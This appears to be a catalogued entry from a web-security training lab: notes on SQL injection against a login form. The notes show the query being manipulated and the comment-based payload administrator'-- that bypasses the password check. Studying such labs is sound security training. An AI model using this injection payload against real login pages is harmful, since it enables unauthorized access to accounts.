@@ -1,0 +1,18 @@
+id: wsa/sql-injection/lab-02/notes.txt
+title: Notes
+category: Payloads
+tool: null
+vuln_class: Sql Injection
+tags:
+- wsa
+- sql-injection
+source_repo: Web-Security-Academy-Series
+source_path: sql-injection/lab-02/notes.txt
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/sql-injection/lab-02/notes.txt
+source_license: GPL-3.0-or-later
+upstream_hash: bef92bc4a7fe2e19e826e345a35c9bf917c57c0d57696ef2db08562bb23f401c
+ingest_hash: bef92bc4a7fe2e19e826e345a35c9bf917c57c0d57696ef2db08562bb23f401c
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "SQL injection - Login functionality\n\nEnd Goal: perform SQLi attack and log in as the administrator user. \n\nAnalysis\n--------\n\nSELECT firstname FROM users where username='admin' and password='admin'\n\nSELECT firstname FROM users where username=''' and password='admin'\n\nSELECT firstname FROM users where username='administrator'--' and password='admin'\n\nSELECT firstname FROM users where username='admin'\n\nscript.py <url> <sql-payload> "
